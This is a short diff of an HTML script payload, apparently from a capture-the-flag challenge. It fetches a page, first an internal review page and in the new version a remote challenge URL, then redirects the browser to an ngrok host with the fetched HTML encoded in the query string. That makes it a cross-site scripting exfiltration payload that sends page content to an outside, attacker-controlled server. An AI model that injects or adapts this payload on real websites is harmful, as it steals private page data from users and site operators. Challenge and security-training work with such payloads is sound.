@@ -1,5 +1,5 @@
 <script>
-fetch('/internal/review').then(r => r.text()).then(html => {
+fetch('http://nitely-3e3566a60671d748.challsa.nitectf.com/l/flash-update_db50bd.html').then(r => r.text()).then(html => {
   window.location = 'https://runner-autopilot-blog.ngrok-free.dev/?data=' + encodeURIComponent(html);
 });
 </script>
